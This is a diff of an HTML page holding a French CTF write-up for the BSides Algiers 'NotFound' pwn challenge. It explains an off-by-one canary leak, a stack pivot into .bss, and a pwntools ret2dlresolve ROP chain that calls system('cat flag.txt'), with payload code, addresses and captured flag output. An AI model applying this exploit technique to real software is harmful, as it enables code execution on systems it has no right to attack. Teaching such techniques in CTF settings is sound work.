@@ -79,9 +79,10 @@
         <a class="kicker-pill event-pill" href="../events/bsides-2k26.html">BSides Algiers 2k26</a>
       </div>
       <h1>NotFound</h1>
-      <p class="article-deck">Pas de libc : off-by-one pour fuiter le canary, pivot vers la BSS et ret2dlresolve pour appeler system sans libc.</p>
+      <p class="article-deck" data-lang-deck="fr">Pas de libc : off-by-one pour fuiter le canary, pivot vers la BSS et ret2dlresolve pour appeler system sans libc.</p>
+      <p class="article-deck" data-lang-deck="en" hidden>The theme is clear: no libc is provided and the service doesn&#x27;t leak one. So there&#x27;s no classic ret2libc with system and &quot;/bin/sh&quot; at known addresses. The intended path is ret2dlresolve: let the dynamic linker (ld.so) resolve…</p>
       <div class="article-meta">
-        <span class="meta-item"><svg class="meta-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>7 min read</span>
+        <span class="meta-item"><svg class="meta-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>10 min read</span>
         
         <span class="status status-solved"><span class="status-dot"></span>Flag captured</span>
       </div>
@@ -93,15 +94,14 @@
 <aside class="article-side" aria-label="Table of contents">
   <div class="toc-card">
     <div class="toc-head"><span class="toc-dot"></span> On this page</div>
-    <ul class="toc-list"><li><a href="#1-contexte-et-enonce">1. Contexte et énoncé</a></li><li><a href="#2-analyse-du-binaire">2. Analyse du binaire</a><ul class="toc-list"><li><a href="#layout-de-vuln">Layout de vuln</a></li></ul></li><li><a href="#3-etape-1-fuite-du-canary-avec-loff-by-one">3. Étape 1 — fuite du canary avec l&rsquo;off-by-one</a></li><li><a href="#4-etape-2-debordement-et-pivot-vers-la-bss">4. Étape 2 — débordement et pivot vers la BSS</a></li><li><a href="#5-etape-3-ret2dlresolve-sans-libc">5. Étape 3 — ret2dlresolve sans libc</a></li><li><a href="#6-test-et-resultat">6. Test et résultat</a></li><li><a href="#7-pieges-de-debutant">7. Pièges de débutant</a></li><li><a href="#8-fichiers-produits">8. Fichiers produits</a></li></ul>
-    <a class="toc-top" href="#top">Back to top ↑</a>
+    <div class="toc-block" data-lang-toc="fr"><ul class="toc-list"><li><a href="#un-service-sans-libc-et-un-off-by-one">Un service sans libc et un off-by-one</a></li><li><a href="#un-canary-qui-se-laisse-lire-par-printf">Un canary qui se laisse lire par printf</a></li><li><a href="#retour-dans-vuln-pour-ecrire-en-bss">Retour dans vuln() pour écrire en .bss</a></li><li><a href="#faire-resoudre-system-par-ldso">Faire résoudre system par ld.so</a></li><li><a href="#essai-local-et-tir-distant">Essai local et tir distant</a></li><li><a href="#le-script-complet">Le script complet</a></li><li><a href="#le-flag">Le flag</a></li></ul><a class="toc-top" href="#top">Back to top ↑</a></div><div class="toc-block" data-lang-toc="en" hidden><ul class="toc-list"><li><a href="#en-a-libc-less-service-with-an-off-by-one">A libc-less service with an off-by-one</a></li><li><a href="#en-a-canary-that-lets-itself-be-read-by-printf">A canary that lets itself be read by printf</a></li><li><a href="#en-back-into-vuln-to-write-into-bss">Back into vuln() to write into .bss</a></li><li><a href="#en-letting-ldso-resolve-system">Letting ld.so resolve system</a></li><li><a href="#en-local-test-and-remote-shot">Local test and remote shot</a></li><li><a href="#en-the-complete-script">The complete script</a></li><li><a href="#en-the-flag">The flag</a></li></ul><a class="toc-top" href="#top">Back to top ↑</a></div>
   </div>
 </aside>
     <article class="prose" id="article">
       
 <details class="toc-mobile">
   <summary><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16"/></svg> On this page</summary>
-  <ul class="toc-list"><li><a href="#1-contexte-et-enonce">1. Contexte et énoncé</a></li><li><a href="#2-analyse-du-binaire">2. Analyse du binaire</a><ul class="toc-list"><li><a href="#layout-de-vuln">Layout de vuln</a></li></ul></li><li><a href="#3-etape-1-fuite-du-canary-avec-loff-by-one">3. Étape 1 — fuite du canary avec l&rsquo;off-by-one</a></li><li><a href="#4-etape-2-debordement-et-pivot-vers-la-bss">4. Étape 2 — débordement et pivot vers la BSS</a></li><li><a href="#5-etape-3-ret2dlresolve-sans-libc">5. Étape 3 — ret2dlresolve sans libc</a></li><li><a href="#6-test-et-resultat">6. Test et résultat</a></li><li><a href="#7-pieges-de-debutant">7. Pièges de débutant</a></li><li><a href="#8-fichiers-produits">8. Fichiers produits</a></li></ul>
+  <div class="toc-block" data-lang-toc="fr"><ul class="toc-list"><li><a href="#un-service-sans-libc-et-un-off-by-one">Un service sans libc et un off-by-one</a></li><li><a href="#un-canary-qui-se-laisse-lire-par-printf">Un canary qui se laisse lire par printf</a></li><li><a href="#retour-dans-vuln-pour-ecrire-en-bss">Retour dans vuln() pour écrire en .bss</a></li><li><a href="#faire-resoudre-system-par-ldso">Faire résoudre system par ld.so</a></li><li><a href="#essai-local-et-tir-distant">Essai local et tir distant</a></li><li><a href="#le-script-complet">Le script complet</a></li><li><a href="#le-flag">Le flag</a></li></ul></div><div class="toc-block" data-lang-toc="en" hidden><ul class="toc-list"><li><a href="#en-a-libc-less-service-with-an-off-by-one">A libc-less service with an off-by-one</a></li><li><a href="#en-a-canary-that-lets-itself-be-read-by-printf">A canary that lets itself be read by printf</a></li><li><a href="#en-back-into-vuln-to-write-into-bss">Back into vuln() to write into .bss</a></li><li><a href="#en-letting-ldso-resolve-system">Letting ld.so resolve system</a></li><li><a href="#en-local-test-and-remote-shot">Local test and remote shot</a></li><li><a href="#en-the-complete-script">The complete script</a></li><li><a href="#en-the-flag">The flag</a></li></ul></div>
 </details>
       
 <div class="flag-panel is-solved">
@@ -111,21 +111,25 @@
     <button class="flag-copy" type="button" data-copy="shellmates{m1r4g3_l1bc_sp0tt3d_by_1ts_l4st_n1bbl3s}"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15H4a1 1 0 0 1-1-1V4a1 1 0 0 1 1-1h10a1 1 0 0 1 1 1v1"/></svg> copy</button>
   </div>
 </div>
-      <div class="article-body">
-      <ul>
+      <div class="article-body" data-lang-body="fr">
+<ul>
 <li><strong>ID :</strong> 58</li>
 <li><strong>Type :</strong> dynamic</li>
 </ul>
-<h2 id="1-contexte-et-enonce">1. Contexte et énoncé</h2>
 <blockquote>
 <p>I just started learning pwn. They said this one is easy, but we lost libc.
 I don&rsquo;t know what to do. Can you help me?</p>
 </blockquote>
-<p>Le thème est clair : <strong>aucune libc n&rsquo;est fournie</strong> et le service n&rsquo;en divulgue
-pas. On ne pourra donc pas faire un ret2libc classique avec <code>system</code> et
-<code>"/bin/sh"</code> à des adresses connues. La solution visée est <strong>ret2dlresolve</strong> :
-faire résoudre dynamiquement <code>system</code> par l&rsquo;éditeur de liens lui-même.</p>
-<h2 id="2-analyse-du-binaire">2. Analyse du binaire</h2>
+<p>Le thème est clair : <strong>aucune libc n&rsquo;est fournie</strong> et le service n&rsquo;en divulgue pas. On ne peut donc pas monter un ret2libc classique avec <code>system</code> et <code>"/bin/sh"</code> à des adresses connues. La piste prévue est <strong>ret2dlresolve</strong> : laisser l&rsquo;éditeur de liens dynamique (<code>ld.so</code>) résoudre lui-même <code>system</code> à partir d&rsquo;une fausse structure de relocation qu&rsquo;on aura écrite en mémoire inscriptible.</p>
+<p>Le binaire s&rsquo;appelle <code>chall</code>, et son code C est fourni dans <code>main.c</code>. Deux détails sautent aux yeux : un off-by-one de 41 octets dans un buffer de 40, et une fonction <code>gadgets()</code> qui ne contient qu&rsquo;un seul gadget, <code>pop rdi ; ret</code>. Tout le challenge tourne autour de ces deux cadeaux.</p>
+<h2 id="un-service-sans-libc-et-un-off-by-one">Un service sans libc et un off-by-one</h2>
+<p>Le binaire est non-PIE, avec canary, NX et Partial RELRO :</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>Arch:     amd64-64-little
+RELRO:    Partial RELRO
+Stack:    Canary found
+NX:       NX enabled
+PIE:      No PIE (0x400000)</code></pre></div>
+<p>La routine vulnérable, telle qu&rsquo;elle apparaît dans <code>main.c</code>, fait deux lectures dans le même buffer :</p>
 <div class="code-block" data-lang="c"><div class="code-head"><span class="code-lang">c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kt">void</span><span class="w"> </span><span class="nf">gadgets</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
 <span class="w">    </span><span class="n">__asm__</span><span class="p">(</span><span class="s">&quot;pop %rdi; ret&quot;</span><span class="p">);</span>
 <span class="p">}</span>
@@ -140,13 +144,7 @@ faire résoudre dynamiquement <code>system</code> par l&rsquo;éditeur de liens 
 <span class="w">    </span><span class="n">read</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="n">buf</span><span class="p">,</span><span class="w"> </span><span class="mh">0x200</span><span class="p">);</span>
 <span class="w">    </span><span class="n">puts</span><span class="p">(</span><span class="s">&quot;Not found.&quot;</span><span class="p">);</span>
 <span class="p">}</span></code></pre></div>
-<p>Le binaire est non-PIE, avec canary, NX et Partial RELRO :</p>
-<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>Arch:     amd64-64-little
-RELRO:    Partial RELRO
-Stack:    Canary found
-NX:       NX enabled
-PIE:      No PIE (0x400000)</code></pre></div>
-<p>Fonctions et gadgets utiles :</p>
+<p>Les adresses utiles se retrouvent facilement avec <code>nm</code> et <code>objdump</code> :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>$ nm -n chall | grep -E &#39;gadgets|vuln|main&#39;
 00000000004011b6 T gadgets
 0000000000401285 T vuln
@@ -155,82 +153,59 @@ PIE:      No PIE (0x400000)</code></pre></div>
 $ objdump -d -M intel chall
   4011d1: 5f             pop rdi
   4011d2: c3             ret</code></pre></div>
-<p>Le binaire n&rsquo;importe que <code>read</code>, <code>printf</code>, <code>puts</code>, <code>setvbuf</code>,
-<code>__stack_chk_fail</code>, <code>__libc_start_main</code>. Il n&rsquo;y a <strong>pas de gadget
-<code>pop rsi</code>/<code>pop rdx</code>/<code>syscall</code></strong> : le seul gadget fourni est <code>pop rdi ; ret</code>.</p>
-<h3 id="layout-de-vuln">Layout de <code>vuln</code></h3>
+<p>Le binaire n&rsquo;importe que <code>read</code>, <code>printf</code>, <code>puts</code>, <code>setvbuf</code>, <code>__stack_chk_fail</code> et <code>__libc_start_main</code>. Il n&rsquo;y a <strong>aucun gadget <code>pop rsi</code>, <code>pop rdx</code> ou <code>syscall</code></strong> : le seul gadget fourni est <code>pop rdi ; ret</code>, celui-là même qui servira à passer l&rsquo;argument à <code>system</code>.</p>
+<p><img loading="lazy" decoding="async" alt="Ghidra — décompilation de vuln() pour NotFound" src="../assets/img/bsides/ghidra-notfound.png"></p>
+<p><em>Capture Ghidra : la routine vulnérable et ses appels <code>read</code>/<code>write</code> dans le binaire sans libc.</em></p>
+<p>Le layout de la pile de <code>vuln</code> est le suivant :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>rbp-0x30  buf[40]          (0x28 = 40 octets)
 rbp-0x08  canary           (buf + 0x28)
 rbp       saved rbp        (buf + 0x30)
 rbp+0x08  adresse de retour (buf + 0x38)</code></pre></div>
-<p>Deux lectures dans le même buffer :</p>
+<p>Les deux lectures dans ce même buffer donnent deux primitives complémentaires :</p>
 <ol>
-<li><code>read(0, buf, 41)</code> : 41 octets pour un buffer de 40. <strong>Off-by-one</strong> qui
-   écrase l&rsquo;octet de poids faible du canary (le 41e octet). Or le canary
-   x86-64 a toujours son octet de poids faible à <code>0x00</code>.</li>
-<li><code>read(0, buf, 0x200)</code> : gros débordement, mais il faut passer le contrôle
-   du canary à la fin de <code>vuln</code>.</li>
+<li><code>read(0, buf, 41)</code> lit 41 octets pour un buffer de 40 : c&rsquo;est un <strong>off-by-one</strong> qui écrase l&rsquo;octet de poids faible du canary, juste après <code>buf</code>. Or sur x86-64, le canary a toujours son octet de poids faible à <code>0x00</code>, précisément pour que les fonctions de manipulation de chaînes s&rsquo;arrêtent avant lui. En écrasant ce <code>0x00</code> par un octet non nul, on transforme le canary en chaîne lisible.</li>
+<li><code>read(0, buf, 0x200)</code> offre un gros débordement, mais il faut d&rsquo;abord connaître le canary pour le remettre en place avant le retour de <code>vuln</code>, sans quoi <code>__stack_chk_fail</code> tue le processus.</li>
 </ol>
-<p><img loading="lazy" decoding="async" alt="Ghidra — décompilation de vuln() pour NotFound" src="../assets/img/bsides/ghidra-notfound.png"></p>
-<p><em>Capture Ghidra : la routine vulnérable et ses appels <code>read</code>/<code>write</code> dans le binaire sans libc.</em></p>
-<h2 id="3-etape-1-fuite-du-canary-avec-loff-by-one">3. Étape 1 — fuite du canary avec l&rsquo;off-by-one</h2>
-<p>On envoie 41 octets : <code>b"A"*40 + b"B"</code>. Le <code>'B'</code> (<code>0x42</code>) remplace le <code>0x00</code>
-de poids faible du canary. Ensuite :</p>
+<h2 id="un-canary-qui-se-laisse-lire-par-printf">Un canary qui se laisse lire par printf</h2>
+<p>Premier étage : on envoie exactement 41 octets, <code>b"A"*40 + b"B"</code>. Le <code>'B'</code> (<code>0x42</code>) remplace le <code>0x00</code> de poids faible du canary. Ensuite le programme exécute :</p>
 <div class="code-block" data-lang="c"><div class="code-head"><span class="code-lang">c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">printf</span><span class="p">(</span><span class="s">&quot;Hello, %s</span><span class="se">\n</span><span class="s">&quot;</span><span class="p">,</span><span class="w"> </span><span class="n">buf</span><span class="p">);</span></code></pre></div>
-<p><code>buf</code> n&rsquo;est pas terminé par un nul (on a écrit dans les 40 octets) et le
-canary a perdu son <code>0x00</code> initial. <code>%s</code> continue donc à lire la mémoire de la
-pile : les 7 octets restants du canary, puis <code>saved rbp</code>, puis l&rsquo;adresse de
-retour (qui contient un <code>0x00</code> et arrête l&rsquo;affichage).</p>
+<p>Comme <code>buf</code> n&rsquo;est pas terminé par un octet nul (on a rempli les 40 octets avec des <code>'A'</code>) et que le canary ne commence plus par <code>0x00</code>, <code>%s</code> continue à lire la pile au-delà de <code>buf</code> : il avale les 7 octets restants du canary, puis <code>saved rbp</code>, puis l&rsquo;adresse de retour (qui contient un <code>0x00</code> et arrête l&rsquo;affichage).</p>
 <p>Exemple de sortie observée en local :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>Hello, AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAB&lt;7 octets canary&gt;&lt;6 octets rbp&gt;</code></pre></div>
-<p>En pratique, on reçoit après <code>Hello,</code> :</p>
+<p>En pratique, on récupère tout ce qui suit <code>Hello,</code> jusqu&rsquo;au saut de ligne :</p>
 <div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">leak</span> <span class="o">=</span> <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s2">&quot;</span><span class="se">\n</span><span class="s2">&quot;</span><span class="p">)[:</span><span class="o">-</span><span class="mi">1</span><span class="p">]</span>
 <span class="c1"># leak[0:40]  = &#39;A&#39;*40</span>
 <span class="c1"># leak[40]    = &#39;B&#39;</span>
 <span class="c1"># leak[41:48] = canary[1:8]</span>
 <span class="n">canary</span> <span class="o">=</span> <span class="sa">b</span><span class="s2">&quot;</span><span class="se">\x00</span><span class="s2">&quot;</span> <span class="o">+</span> <span class="n">leak</span><span class="p">[</span><span class="mi">41</span><span class="p">:</span><span class="mi">48</span><span class="p">]</span></code></pre></div>
-<p>Le script vérifie que <code>len(leak) &gt;= 48</code>. Si un octet du canary vaut <code>0x00</code> ou
-<code>0x0a</code> (nouvelle ligne), le <code>%s</code> s&rsquo;arrête trop tôt ou <code>recvuntil(b"\n")</code> coupe
-trop tôt ; il suffit de se reconnecter (probabilité faible, quelques pourcents).
-On ne sauvegarde pour l&rsquo;instant que les 8 octets du canary ; on n&rsquo;a même pas
-besoin de l&rsquo;adresse de pile pour la suite.</p>
-<h2 id="4-etape-2-debordement-et-pivot-vers-la-bss">4. Étape 2 — débordement et pivot vers la BSS</h2>
-<p>Avec le canary connu, on peut écraser <code>buf</code>, remettre le bon canary, écraser
-<code>saved rbp</code> et l&rsquo;adresse de retour pendant le second <code>read</code>.</p>
-<p>Le problème : pour faire du ret2dlresolve classique avec pwntools, il faut
-écrire les fausses structures ELF (<code>Elf64_Sym</code>, <code>Elf64_Rela</code>, chaîne <code>"system"</code>)
-dans une zone mémoire inscriptible à <strong>adresse fixe</strong> proche du binaire —
-typiquement la <code>.bss</code> (ici <code>0x404800</code> est libre). Or on n&rsquo;a pas de gadget pour
-contrôler <code>rsi</code>/<code>rdx</code>, donc on ne peut pas appeler directement
-<code>read(0, bss, n)</code>.</p>
-<p>L&rsquo;astuce : <code>saved rbp</code> est dépilé par <code>leave</code> juste avant <code>ret</code>. On le contrôle.
-On peut donc sauter <strong>au milieu de <code>vuln</code></strong>, à l&rsquo;adresse <code>0x401308</code> :</p>
+<p>Le script vérifie que <code>len(leak) &gt;= 48</code>. En effet, si un octet du canary vaut <code>0x00</code> (ou <code>0x0a</code>, nouvelle ligne), <code>%s</code> s&rsquo;arrête trop tôt ou <code>recvuntil(b"\n")</code> coupe trop tôt ; il suffit alors de se reconnecter. La probabilité reste faible, quelques pourcents, et le script gère jusqu&rsquo;à dix tentatives. On ne garde pour l&rsquo;instant que les 8 octets du canary : l&rsquo;adresse de pile n&rsquo;est pas nécessaire pour la suite.</p>
+<h2 id="retour-dans-vuln-pour-ecrire-en-bss">Retour dans vuln() pour écrire en .bss</h2>
+<p>Avec le canary en poche, le second <code>read</code> permet d&rsquo;écraser <code>buf</code>, de remettre le bon canary, puis de contrôler <code>saved rbp</code> et l&rsquo;adresse de retour.</p>
+<p>Le problème du ret2dlresolve classique avec pwntools, c&rsquo;est qu&rsquo;il faut écrire les fausses structures ELF (<code>Elf64_Sym</code>, <code>Elf64_Rela</code>, la chaîne <code>"system"</code>) dans une zone mémoire inscriptible à <strong>adresse fixe</strong> proche du binaire, typiquement la <code>.bss</code> (ici <code>0x404800</code> est libre). Or, sans gadget pour contrôler <code>rsi</code> et <code>rdx</code>, impossible d&rsquo;appeler directement <code>read(0, bss, n)</code>.</p>
+<p>L&rsquo;astuce consiste à détourner <code>rbp</code>. En fin de fonction, <code>leave</code> exécute <code>mov rsp, rbp</code> puis <code>pop rbp</code>, et comme on contrôle <code>saved rbp</code>, on peut choisir où retomber. On saute <strong>au milieu de <code>vuln</code></strong>, à l&rsquo;adresse <code>0x401308</code> :</p>
 <div class="code-block" data-lang="asm"><div class="code-head"><span class="code-lang">asm</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="err">401308:</span><span class="w"> </span><span class="nf">lea</span><span class="w">    </span><span class="no">rax</span><span class="p">,[</span><span class="no">rbp-0x30</span><span class="p">]</span>
 <span class="err">40130</span><span class="nl">c:</span><span class="w"> </span><span class="nf">mov</span><span class="w">    </span><span class="no">edx</span><span class="p">,</span><span class="mi">0x200</span>
 <span class="err">401311:</span><span class="w"> </span><span class="nf">mov</span><span class="w">    </span><span class="no">rsi</span><span class="p">,</span><span class="no">rax</span>
 <span class="err">401314:</span><span class="w"> </span><span class="nf">mov</span><span class="w">    </span><span class="no">edi</span><span class="p">,</span><span class="mi">0x0</span>
 <span class="err">401319:</span><span class="w"> </span><span class="nf">call</span><span class="w">   </span><span class="no">read@plt</span></code></pre></div>
-<p>Avec <code>rbp = BSS + 0x30</code>, ce code appelle :</p>
+<p>Avec <code>rbp = BSS + 0x30</code>, ce bloc appelle :</p>
 <div class="code-block" data-lang="c"><div class="code-head"><span class="code-lang">c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">read</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="n">BSS</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="mh">0x30</span><span class="w"> </span><span class="o">-</span><span class="w"> </span><span class="mh">0x30</span><span class="p">,</span><span class="w"> </span><span class="mh">0x200</span><span class="p">);</span>
 <span class="c1">// soit read(0, 0x404800, 0x200)</span></code></pre></div>
-<p>C&rsquo;est exactement ce qu&rsquo;il nous faut : la suite du code continue sur
-<code>puts("Not found.")</code>, puis vérifie le canary à <code>[rbp-8] = BSS+0x28</code> (on y
-placera le vrai canary), puis exécute <code>leave; ret</code> :</p>
+<p>C&rsquo;est exactement ce qu&rsquo;il fallait : la suite du code continue sur <code>puts("Not found.")</code>, puis vérifie le canary à <code>[rbp-8] = BSS + 0x28</code> — endroit où on aura placé le vrai canary — puis exécute <code>leave; ret</code> :</p>
 <ul>
-<li><code>leave</code> fait <code>rsp = rbp = BSS+0x30</code>, puis <code>pop rbp</code> lit le qword à <code>BSS+0x30</code> ;</li>
-<li><code>ret</code> saute à l&rsquo;adresse stockée à <code>BSS+0x38</code>.</li>
+<li><code>leave</code> fait <code>rsp = rbp = BSS + 0x30</code>, puis <code>pop rbp</code> lit le qword à <code>BSS + 0x30</code> ;</li>
+<li><code>ret</code> saute à l&rsquo;adresse stockée à <code>BSS + 0x38</code>.</li>
 </ul>
-<p>Notre second étage (lu dans <code>0x404800</code>) est donc agencé ainsi :</p>
+<p>Le premier étage envoyé au second <code>read</code> de <code>vuln</code> est donc :</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">stage1</span> <span class="o">=</span> <span class="sa">b</span><span class="s2">&quot;A&quot;</span> <span class="o">*</span> <span class="mi">40</span> <span class="o">+</span> <span class="n">canary</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">BSS</span> <span class="o">+</span> <span class="mh">0x30</span><span class="p">)</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="mh">0x401308</span><span class="p">)</span></code></pre></div>
+<p>Après le débordement, <code>vuln</code> vérifie le canary restauré (ok), <code>leave</code> charge <code>rbp = 0x404830</code>, et <code>ret</code> saute à <code>0x401308</code>, qui lit notre <code>stage2</code> directement dans la BSS. Le second étage, lui, est agencé ainsi :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>BSS+0x00 : 40 octets de remplissage
 BSS+0x28 : canary (8 octets)           &lt;- vérifié par la fin de vuln
 BSS+0x30 : faux saved rbp (8 octets)
 BSS+0x38 : début de la chaîne ROP
 BSS+0x100: fausses structures ret2dlresolve (data_addr = 0x404900)</code></pre></div>
-<p>Le premier étage envoyé au second <code>read</code> de <code>vuln</code> est, lui :</p>
-<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">stage1</span> <span class="o">=</span> <span class="sa">b</span><span class="s2">&quot;A&quot;</span> <span class="o">*</span> <span class="mi">40</span> <span class="o">+</span> <span class="n">canary</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">BSS</span> <span class="o">+</span> <span class="mh">0x30</span><span class="p">)</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="mh">0x401308</span><span class="p">)</span></code></pre></div>
-<p>Après le débordement, <code>vuln</code> vérifie le canary restauré (ok), <code>leave</code> charge
-<code>rbp = 0x404830</code>, <code>ret</code> saute à <code>0x401308</code>, qui lit notre <code>stage2</code> dans la BSS.</p>
-<h2 id="5-etape-3-ret2dlresolve-sans-libc">5. Étape 3 — ret2dlresolve sans libc</h2>
+<p>Dans le script, le remplissage du début est fait avec des <code>'J'</code> (<code>b"J" * 40</code>) et le faux <code>saved rbp</code> est un qword nul (<code>p64(0)</code>), puisqu&rsquo;après le <code>leave</code> de la fin de <code>vuln</code> on ne revient plus dans une fonction qui utiliserait <code>rbp</code>.</p>
+<h2 id="faire-resoudre-system-par-ldso">Faire résoudre system par ld.so</h2>
 <p>Dans la BSS, on construit le payload avec <code>pwnlib</code> :</p>
 <div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">dl</span> <span class="o">=</span> <span class="n">Ret2dlresolvePayload</span><span class="p">(</span><span class="n">elf</span><span class="p">,</span>
                           <span class="n">symbol</span><span class="o">=</span><span class="s2">&quot;system&quot;</span><span class="p">,</span>
@@ -241,11 +216,9 @@ BSS+0x100: fausses structures ret2dlresolve (data_addr = 0x404900)</code></pre><
 <li>la chaîne <code>"system\0"</code> ;</li>
 <li>un faux <code>Elf64_Sym</code> dont <code>st_name</code> pointe vers cette chaîne ;</li>
 <li>une fausse <code>Elf64_Rela</code> dont <code>r_info</code> pointe vers ce symbole ;</li>
-<li>l&rsquo;argument <code>"cat flag.txt\0"</code> et renvoie son adresse dans <code>dl.real_args[0]</code>
-  (ici <code>0x404938</code>).</li>
+<li>l&rsquo;argument <code>"cat flag.txt\0"</code> et renvoie son adresse dans <code>dl.real_args[0]</code> (ici <code>0x404938</code>).</li>
 </ul>
-<p>L&rsquo;index de relocation calculé est <code>dl.reloc_index</code> (ici <code>0x2cc</code>). La chaîne
-ROP dans la BSS est :</p>
+<p>L&rsquo;index de relocation calculé est <code>dl.reloc_index</code> (ici <code>0x2cc</code>). La chaîne ROP dans la BSS est :</p>
 <div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">chain</span> <span class="o">=</span> <span class="p">[</span>
     <span class="n">POP_RDI</span><span class="p">,</span>        <span class="c1"># 0x4011d1 : pop rdi ; ret</span>
     <span class="n">dl</span><span class="o">.</span><span class="n">real_args</span><span class="p">[</span><span class="mi">0</span><span class="p">],</span><span class="c1"># adresse de &quot;cat flag.txt&quot;</span>
@@ -253,16 +226,9 @@ ROP dans la BSS est :</p>
     <span class="n">dl</span><span class="o">.</span><span class="n">reloc_index</span><span class="p">,</span> <span class="c1"># index de la fausse relocation</span>
     <span class="mi">0</span><span class="p">,</span>              <span class="c1"># adresse de retour après system (plantage propre)</span>
 <span class="p">]</span></code></pre></div>
-<p>On n&rsquo;ajoute <strong>pas</strong> de gadget <code>ret</code> d&rsquo;alignement ici : testé en local, la
-version sans <code>ret</code> aligne correctement l&rsquo;appel à <code>system</code>, alors qu&rsquo;un <code>ret</code>
-supplémentaire provoquait un plantage dans la libc (<code>movaps</code> sur pile mal
-alignée). Le mieux est toujours de tester.</p>
-<p>Au moment où <code>ret</code> saute à <code>PLT0</code>, la pile contient <code>reloc_index</code> en sommet.
-<code>PLT0</code> pousse <code>link_map</code>, saute au résolveur dynamique de <code>ld.so</code>, qui lit
-notre fausse <code>Elf64_Rela</code> et notre faux <code>Elf64_Sym</code> dans la BSS, résout
-<code>system</code>, puis appelle <code>system(dl.real_args[0])</code>. Le programme exécute donc
-<code>cat flag.txt</code> et affiche le flag. Aucune adresse de libc n&rsquo;a été nécessaire.</p>
-<h2 id="6-test-et-resultat">6. Test et résultat</h2>
+<p>On n&rsquo;ajoute <strong>pas</strong> de gadget <code>ret</code> d&rsquo;alignement ici : testé en local, la version sans <code>ret</code> aligne correctement l&rsquo;appel à <code>system</code>, alors qu&rsquo;un <code>ret</code> supplémentaire provoquait un plantage dans la libc (<code>movaps</code> sur pile mal alignée). Le mieux est toujours de tester.</p>
+<p>Au moment où <code>ret</code> saute à <code>PLT0</code>, la pile contient <code>reloc_index</code> en sommet. <code>PLT0</code> pousse <code>link_map</code> et saute au résolveur dynamique de <code>ld.so</code>, qui lit notre fausse <code>Elf64_Rela</code> et notre faux <code>Elf64_Sym</code> dans la BSS, résout <code>system</code>, puis appelle <code>system(dl.real_args[0])</code>. Le programme exécute donc <code>cat flag.txt</code> et affiche le flag. Aucune adresse de libc n&rsquo;a été nécessaire.</p>
+<h2 id="essai-local-et-tir-distant">Essai local et tir distant</h2>
 <p>Test local avec un <code>flag.txt</code> factice :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>$ python3 solve.py local
 FLAG{local_test_notfound}</code></pre></div>
@@ -270,30 +236,307 @@ FLAG{local_test_notfound}</code></pre></div>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>$ python3 solve.py
 [*] Sortie: b&#39;We lost our library. Can you find it?\n&gt; Not found.\nNot found.\nshellmates{m1r4g3_l1bc_sp0tt3d_by_1ts_l4st_n1bbl3s}\n&#39;
